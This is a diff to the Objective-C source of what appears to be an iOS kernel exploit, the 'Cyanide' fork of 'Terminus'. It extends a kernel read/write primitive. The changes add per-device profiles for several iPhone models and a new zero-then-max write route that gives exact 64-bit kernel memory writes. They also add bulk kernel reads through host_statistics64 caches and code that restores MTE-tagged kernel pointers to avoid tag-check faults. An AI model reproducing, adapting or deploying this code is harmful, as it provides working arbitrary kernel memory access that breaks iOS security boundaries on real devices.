@@ -1,3 +1,8 @@
+// Part of Terminus, https://github.com/Revealer-team/Terminus
+// Copyright (C) 2026 Terminus contributors. License: GPL-3.0.
+// Modified for Cyanide since 2026-12-26. See PROVENANCE.txt and
+// LICENSE-Terminus-GPL-3.0.txt in Cyanide/terminus.
+
 #import "krw_internal.h"
 
 #import "kaslr_slide.h"
@@ -21,6 +26,18 @@
 #import <stdlib.h>
 #import <string.h>
 #import <unistd.h>
+
+// iOS 27 expands vm_statistics64 to 0x1a0 bytes / 104 words, but this tree may
+// be built against an older SDK whose struct is smaller. The primitive treats
+// the host_statistics64 reply as an opaque cache buffer; only its size and word
+// count matter, so define an exact-size stand-in instead of using the SDK
+// typedef.
+typedef struct {
+    uint64_t words[0x34];
+} CYANIDE_VM_STATISTICS64;
+#define CYANIDE_HOST_VM_INFO64_COUNT ((mach_msg_type_number_t)0x68)
+_Static_assert(sizeof(CYANIDE_VM_STATISTICS64) == 0x1a0,
+               "iOS 27 HOST_VM_INFO64 layout must be 0x1a0 bytes");
 
 static NSString *const KRWErrorDomain = @"com.0xjohnny.krw";
 
@@ -114,20 +131,6 @@ static const NSUInteger kMaxWriteValueLowOffsets[3] = {
     0x6aa8, 0x5cc8, 0x4ca0,
 };
 
-// iOS 27 SDK compatibility for Cyanide-iOS27:
-// Xcode 26.x ships an older vm_statistics64 definition. The iOS 27 kernel
-// host_statistics64 ABI uses 104 uint32 words (0x1a0 bytes). Define the
-// exact iOS 27 layout locally so the IPA can be built with Xcode 26.x
-// without weakening the compile-time layout check.
-#define CY_IOS27_HOST_VM_INFO64_COUNT 104
-typedef struct {
-    uint32_t words[CY_IOS27_HOST_VM_INFO64_COUNT];
-} cy_ios27_vm_statistics64_data_t;
-
-_Static_assert(sizeof(cy_ios27_vm_statistics64_data_t) == 0x1a0,
-               "24B156 HOST_VM_INFO64 layout changed");
-_Static_assert(CY_IOS27_HOST_VM_INFO64_COUNT == 0x68,
-               "24B156 HOST_VM_INFO64 count changed");
 _Static_assert(HOST_EXTMOD_INFO64_COUNT == 0x0c,
                "HOST_EXTMOD_INFO64 count changed");
 
@@ -250,6 +253,24 @@ static NSString *Hex64(uint64_t value) {
 static BOOL UsesComposedExactWrite(const KRWTargetProfile *profile) {
     return profile &&
         (profile->capabilities & KRWCapabilityTransientZeroWrite) != 0;
+}
+
+static BOOL ProfileAcceptsCompletedModelLoad(const KRWTargetProfile *profile) {
+    // iPhone16,1 (15 Pro) shares the exact 24A446 kernelcache and H18 carrier
+    // with iPhone16,2 (15 Pro Max), so its model loads complete the same way.
+    return profile && profile->machine &&
+        (strcmp(profile->machine, "iPhone16,2") == 0 ||
+         strcmp(profile->machine, "iPhone16,1") == 0);
+}
+
+// H12's native zero carrier leaves parser residue in the target. The
+// unsigned-max store that follows hides it under a kernel pointer, but a small
+// value comes out wrong: on iPhone12,3/24B156, 0x2 landed as 0x8707 and 0x304
+// as 0x9a97. Clear the target through the residue-free direct route for those.
+static BOOL NeedsH12CleanZero(const KRWTargetProfile *profile,
+                              uint64_t value) {
+    return profile && profile->hwxCPUSubtype == 3 &&
+        profile->zeroMapCount == 1 && value != 0 && (value >> 48) == 0;
 }
 
 static NSString *ComposedExactWriteRoute(const KRWTargetProfile *profile) {
@@ -383,19 +404,19 @@ static NSData *HostVMInfo64Copy(NSUInteger calls,
                                 kern_return_t *lastReturn,
                                 mach_msg_type_number_t *lastCount) {
     if (calls == 0) calls = 1;
-    cy_ios27_vm_statistics64_data_t stats = {0};
+    CYANIDE_VM_STATISTICS64 stats = {0};
     kern_return_t kr = KERN_FAILURE;
     mach_msg_type_number_t count = 0;
     for (NSUInteger i = 0; i < calls; ++i) {
         memset(&stats, 0, sizeof(stats));
-        count = CY_IOS27_HOST_VM_INFO64_COUNT;
+        count = CYANIDE_HOST_VM_INFO64_COUNT;
         kr = host_statistics64(mach_host_self(), HOST_VM_INFO64,
                                (host_info64_t)&stats, &count);
-        if (kr != KERN_SUCCESS || count != CY_IOS27_HOST_VM_INFO64_COUNT) break;
+        if (kr != KERN_SUCCESS || count != CYANIDE_HOST_VM_INFO64_COUNT) break;
     }
     if (lastReturn) *lastReturn = kr;
     if (lastCount) *lastCount = count;
-    if (kr != KERN_SUCCESS || count != CY_IOS27_HOST_VM_INFO64_COUNT) return nil;
+    if (kr != KERN_SUCCESS || count != CYANIDE_HOST_VM_INFO64_COUNT) return nil;
     return [NSData dataWithBytes:&stats length:sizeof(stats)];
 }
 
@@ -408,7 +429,7 @@ static kern_return_t HostStatisticsFill(host_flavor_t flavor,
                                         NSUInteger calls,
                                         uint32_t *out,
                                         mach_msg_type_number_t *lastCount) {
-    if (expectedCount == 0 || expectedCount > CY_IOS27_HOST_VM_INFO64_COUNT) {
+    if (expectedCount == 0 || expectedCount > CYANIDE_HOST_VM_INFO64_COUNT) {
         return KERN_FAILURE;
     }
     if (calls == 0) calls = 1;
@@ -430,8 +451,8 @@ static NSData *HostStatisticsCacheCopy(host_flavor_t flavor,
                                        NSUInteger calls,
                                        kern_return_t *lastReturn,
                                        mach_msg_type_number_t *lastCount) {
-    if (expectedCount == 0 || expectedCount > CY_IOS27_HOST_VM_INFO64_COUNT) return nil;
-    uint32_t words[CY_IOS27_HOST_VM_INFO64_COUNT] = {0};
+    if (expectedCount == 0 || expectedCount > CYANIDE_HOST_VM_INFO64_COUNT) return nil;
+    uint32_t words[CYANIDE_HOST_VM_INFO64_COUNT] = {0};
     mach_msg_type_number_t count = 0;
     kern_return_t kr = HostStatisticsFill(flavor, expectedCount, calls, words,
                                           &count);
@@ -1887,10 +1908,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         dispatch_group_async(keepalive,
                              dispatch_get_global_queue(
                                  QOS_CLASS_USER_INITIATED, 0), ^{
-            cy_ios27_vm_statistics64_data_t stats;
+            CYANIDE_VM_STATISTICS64 stats;
             while (gKRWZeroRelayKeepalive) {
                 memset(&stats, 0, sizeof(stats));
-                mach_msg_type_number_t count = CY_IOS27_HOST_VM_INFO64_COUNT;
+                mach_msg_type_number_t count = CYANIDE_HOST_VM_INFO64_COUNT;
                 host_statistics64(mach_host_self(), HOST_VM_INFO64,
                                   (host_info64_t)&stats, &count);
                 usleep(40 * 1000);
@@ -2312,8 +2333,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 }
 
 - (BOOL)acceptsCompletedModelLoad:(KRWModelLoadResult *)result {
-    return _profile && _profile->machine &&
-        strcmp(_profile->machine, "iPhone16,2") == 0 && result &&
+    return ProfileAcceptsCompletedModelLoad(_profile) && result &&
         !result.exceptionRaised && result.loaded &&
         result.programHandle != 0 && !result.loadError;
 }
@@ -2965,6 +2985,16 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     return YES;
 }
 
+- (BOOL)h12CleanWrite64AtAddress:(uint64_t)address
+                           value:(uint64_t)value
+                      loadResult:(KRWModelLoadResult * _Nullable * _Nullable)loadResult
+                           error:(NSError **)error {
+    if (loadResult) *loadResult = nil;
+    return [self write64ExactAtAddress:address value:0 error:error] &&
+        [self write64MaxAtAddress:address value:value
+                       loadResult:loadResult error:error];
+}
+
 - (BOOL)write64ExactAtAddress:(uint64_t)address
                          value:(uint64_t)value
                          error:(NSError **)error {
@@ -2986,11 +3016,16 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         // Clear the target first so the unsigned-max carrier produces the
         // requested value exactly. UINT64_MAX needs no destructive clear.
         const BOOL transientTargetZero = value != UINT64_MAX;
-        BOOL issued = transientTargetZero ?
+        const BOOL cleanZero = NeedsH12CleanZero(_profile, value);
+        BOOL issued = cleanZero ?
+            [self h12CleanWrite64AtAddress:address value:value
+                                loadResult:NULL error:error] :
+            transientTargetZero ?
             [self bootstrapWrite64AtAddress:address value:value error:error] :
             [self write64MaxAtAddress:address value:value error:error];
         if (!issued) return NO;
-        NSString *route = ComposedExactWriteRoute(_profile);
+        NSString *route = cleanZero ? @"h12_direct_zero_max" :
+            ComposedExactWriteRoute(_profile);
         // H18 loadModelData can return before the final mapped store is
         // visible. Its hardware-bounded completion window does not apply to
         // the synchronous H12 post-store reject.
@@ -3167,7 +3202,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // bytes, so the persistent caller-stack overwrite moves back two planes
     // on H18.  The callee-saved x22/x19 lanes remain 97/98 and 103/104.
     const BOOL h18ExactLayout = _profile->zeroMapCount == 2;
-    const uint32_t callerProcedureLowPlane = h18ExactLayout ? 163 : 165;
+    // A profile can name the plane itself (iPhone14,5/24B156).
+    const uint32_t callerProcedureLowPlane =
+        _profile->exactCallerProcedureLowPlane
+            ? _profile->exactCallerProcedureLowPlane
+            : (h18ExactLayout ? 163 : 165);
     const uint32_t callerProcedureHighPlane =
         callerProcedureLowPlane + 1;
     BOOL patched =
@@ -3200,12 +3239,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         result.loaded, result.exceptionRaised, result.programHandle,
         result.numInputs, result.numOutputs,
         result.errorChain ?: @"missing-result", _allowCompletedExactLoad]];
-    BOOL h18Completed = (_allowCompletedExactLoad &&
+    BOOL h18Completed = _allowCompletedExactLoad &&
         _profile->zeroMapCount == 2 && result &&
         !result.exceptionRaised && result.loaded && result.programHandle != 0 &&
-        result.numInputs == 16 && result.numOutputs == 2 && !result.loadError) ||
-        [self acceptsCompletedModelLoad:result];
-    if (!result || (!h18Completed &&
+        result.numInputs == 16 && result.numOutputs == 2 && !result.loadError;
+    BOOL completed = h18Completed || [self acceptsCompletedModelLoad:result];
+    if (!result || (!completed &&
         ![self expectedFailResult:result op:@"write64_exact" error:error])) {
         _exactScratchReady = NO;
         if (!result && error && !*error) {
@@ -3217,7 +3256,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     [self emit:[NSString stringWithFormat:
         @"write64_exact PASS target=%@ value=%@ transport=%@ transient_target_zero=0 controls_ms=%llu carrier_ms=%llu total_ms=%llu",
         Hex64(address), Hex64(value),
-        h18Completed ? @"loaded" : @"post-store-reject", controlsMs, carrierMs,
+        completed ? @"loaded" : @"post-store-reject", controlsMs, carrierMs,
         ElapsedMilliseconds(exactStart)]];
     // Every direct exact invocation borrows the read graph's aux/envelope
     // links for its descriptor vector. Force the next read to republish the
@@ -3957,8 +3996,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _profile->bulkReadAckDataBase == 0 ||
         _profile->bulkReadAckFlavor == 0 ||
         _profile->bulkReadAckCount == 0 ||
-        _profile->bulkReadCount > CY_IOS27_HOST_VM_INFO64_COUNT ||
-        _profile->bulkReadAckCount > CY_IOS27_HOST_VM_INFO64_COUNT ||
+        _profile->bulkReadCount > CYANIDE_HOST_VM_INFO64_COUNT ||
+        _profile->bulkReadAckCount > CYANIDE_HOST_VM_INFO64_COUNT ||
         windowSize != 16 || ackWindowSize < sizeof(uint64_t) ||
         ackWindowSize > kKernelPageSize ||
         __builtin_add_overflow(_profile->bulkReadControlBase,
@@ -4147,6 +4186,51 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             cleanupError ? [NSString stringWithFormat:@" (%@)",
                 cleanupError.localizedDescription] : @""]
                          code:84 error:error];
+    }
+    // The H18 max carrier can touch the neighboring qword. When the primary
+    // cache data pointer sits there, it can lose its MTE tag and the frozen
+    // host_statistics64 copyout below faults in the kernel (Kernel tag check
+    // fault). Read the pointer back through the frozen ack cache (which never
+    // dereferences it) and put the original tagged/static pointer back before
+    // the host statistics call.
+    uint64_t pointerAfterFreeze = 0;
+    NSError *afterFreezeError = nil;
+    if (![self copyBulkReadAcknowledgedPointer:&pointerAfterFreeze
+                                        error:&afterFreezeError]) {
+        NSError *cleanupError = nil;
+        BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+        return [self fail:[NSString stringWithFormat:
+            @"bulk primary-cache pointer read after freeze failed: %@; cleanup=%@%@",
+            afterFreezeError.localizedDescription ?: @"unknown",
+            cleaned ? @"PASS" : @"FAIL",
+            cleanupError ? [NSString stringWithFormat:@" (%@)",
+                cleanupError.localizedDescription] : @""]
+                         code:84 error:error];
+    }
+    [self emit:[NSString stringWithFormat:
+        @"KBULK FREEZE_POINTER observed=%@ expected=%@",
+        Hex64(pointerAfterFreeze), Hex64(originalData)]];
+    if (pointerAfterFreeze != originalData) {
+        NSError *restoreError = nil;
+        BOOL restored = [self write64ExactAtAddress:primaryPointerField
+                                              value:originalData
+                                              error:&restoreError];
+        if (restored) {
+            restored = [self waitForBulkReadDataPointer:originalData
+                                                  phase:@"freeze-restore"
+                                                  error:&restoreError];
+        }
+        if (!restored) {
+            NSError *cleanupError = nil;
+            BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+            return [self fail:[NSString stringWithFormat:
+                @"bulk primary-cache pointer restore failed: %@; cleanup=%@%@",
+                restoreError.localizedDescription ?: @"unknown",
+                cleaned ? @"PASS" : @"FAIL",
+                cleanupError ? [NSString stringWithFormat:@" (%@)",
+                    cleanupError.localizedDescription] : @""]
+                             code:84 error:error];
+        }
     }
     NSData *frozen = HostStatisticsCacheCopy(
         _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
@@ -4359,7 +4443,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             return NO;
         }
 
-        uint32_t words[CY_IOS27_HOST_VM_INFO64_COUNT] = {0};
+        uint32_t words[CYANIDE_HOST_VM_INFO64_COUNT] = {0};
         mach_msg_type_number_t hostCount = 0;
         kern_return_t hostReturn = HostStatisticsFill(
             _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
@@ -4413,7 +4497,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             return [self fail:@"observed write poll limit reached"
                              code:87 error:error];
         }
-        uint32_t words[CY_IOS27_HOST_VM_INFO64_COUNT] = {0};
+        uint32_t words[CYANIDE_HOST_VM_INFO64_COUNT] = {0};
         mach_msg_type_number_t hostCount = 0;
         kern_return_t hostReturn = HostStatisticsFill(
             _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
@@ -4514,6 +4598,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         route = @"max-no-zero";
         issued = [self write64MaxAtAddress:address value:value
                                  loadResult:&maxResult error:&writeError];
+    } else if (NeedsH12CleanZero(_profile, value)) {
+        route = @"h12-direct-zero-max";
+        issued = [self h12CleanWrite64AtAddress:address value:value
+                                     loadResult:&maxResult
+                                          error:&writeError];
     } else if (UsesComposedExactWrite(_profile)) {
         route = ComposedExactWriteRoute(_profile);
         issued = [self bootstrapWrite64AtAddress:address value:value
@@ -4553,6 +4642,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         rollbackIssued = [self write64MaxAtAddress:address value:baseline
                                          loadResult:&rollbackMax
                                               error:&rollbackError];
+    } else if (NeedsH12CleanZero(_profile, baseline)) {
+        rollbackIssued = [self h12CleanWrite64AtAddress:address value:baseline
+                                             loadResult:&rollbackMax
+                                                  error:&rollbackError];
     } else if (UsesComposedExactWrite(_profile)) {
         rollbackIssued = [self bootstrapWrite64AtAddress:address
                                                    value:baseline
